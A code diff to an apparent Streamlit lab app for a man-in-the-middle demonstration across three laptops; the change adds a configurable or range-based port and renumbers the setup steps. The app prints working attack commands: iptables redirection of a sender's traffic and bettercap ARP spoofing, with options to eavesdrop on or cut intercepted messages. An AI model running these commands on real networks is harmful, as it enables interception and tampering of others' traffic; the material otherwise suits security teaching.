@@ -273,7 +273,9 @@ def audio_bytes_from(v):
 try:
     proxy = get_proxy()
     proxy.target_host = st.session_state.get("recv_ip", RECEIVER_IP)
-    proxy.target_port = APP_PORT
+    # fallback relay port (the proxy still auto-detects each connection's real
+    # destination port via SO_ORIGINAL_DST when traffic was redirected)
+    proxy.target_port = int(st.session_state.get("app_port", APP_PORT))
     # channel policy chosen in Phase 1 (default: passive = do NOT interfere)
     proxy.mode = st.session_state.get("channel_mode", "passive")
     intercepts = proxy.get_intercepts()
@@ -424,22 +426,39 @@ with tab1:
 
     sip = sender_ip or "<sender-ip>"
     rip = recv_ip or "<receiver-ip>"
-    st.markdown("### B. Position yourself — run these on the MITM laptop (as root)")
+
+    st.markdown("### B. Which port is the sender using?")
+    colp = st.columns([2, 3])
+    app_port = colp[0].number_input("Receiver's listening port", min_value=1,
+                                    max_value=65535, value=APP_PORT, step=1,
+                                    key="app_port_input")
+    catch_range = colp[1].checkbox(
+        "Don't know the exact port? Redirect a range (12000–13000)", value=False,
+        help="The proxy recovers each connection's real destination port "
+             "automatically (SO_ORIGINAL_DST), so a range still relays correctly.")
+    st.session_state["app_port"] = int(app_port)
+    if proxy:
+        proxy.target_port = int(app_port)   # fallback relay port
+    dport = "12000:13000" if catch_range else str(int(app_port))
+
+    st.markdown("### C. Position yourself — run these on the MITM laptop (as root)")
     st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
             f"sudo iptables -t nat -A PREROUTING -i {iface} -s {sip} "
-            f"-p tcp --dport {APP_PORT} -j REDIRECT --to-port {PROXY_PORT}\n"
+            f"-p tcp --dport {dport} -j REDIRECT --to-port {PROXY_PORT}\n"
             f"sudo bettercap -iface {iface} -eval "
             f"\"set arp.spoof.targets {sip},{rip}; set arp.spoof.fullduplex true; arp.spoof on\"",
             language="bash")
-    st.caption("Leave bettercap running — it holds the spoof. Ctrl+C restores the network.")
+    st.caption("Leave bettercap running — it holds the spoof. Ctrl+C restores the network. "
+               "The proxy auto-detects each connection's real destination port, so it "
+               "relays to the receiver on whatever port the sender actually used.")
 
-    st.markdown("### C. On the other two laptops")
-    st.info(f"**Receiver laptop:** run the peer app, listening on port **{APP_PORT}**.\n\n"
+    st.markdown("### D. On the other two laptops")
+    st.info(f"**Receiver laptop:** run the peer app, listening on port **{int(app_port)}**.\n\n"
             f"**Sender laptop:** run the peer app, set **Receiver IP = `{rip}`** "
-            f"(the receiver's *real* IP — NOT this attacker) and **port = {APP_PORT}**, "
+            f"(the receiver's *real* IP — NOT this attacker) and **port = {int(app_port)}**, "
             f"then record & send.")
 
-    st.markdown("### D. What should the MITM do to the sender's message?")
+    st.markdown("### E. What should the MITM do to the sender's message?")
     st.caption("This only affects traffic **once ARP spoofing + the redirect above are "
                "running**. Before that, the sender and receiver talk directly and the "
                "MITM does nothing. Start on *Eavesdrop* and switch to *Cut* only when "
@@ -455,8 +474,8 @@ with tab1:
     if proxy:
         proxy.mode = st.session_state["channel_mode"]
 
-    st.markdown("### E. Verify the interception worked")
-    st.code(f"sudo tcpdump -i {iface} -n host {sip} and tcp port {APP_PORT}", language="bash")
+    st.markdown("### F. Verify the interception worked")
+    st.code(f"sudo tcpdump -i {iface} -n host {sip} and tcp port {int(app_port)}", language="bash")
     st.markdown(f"**Easiest check:** after the sender sends, the message appears in the "
                 f"**② Decrypt** tab (and the *intercepted messages* counter rises).")
     if proxy:
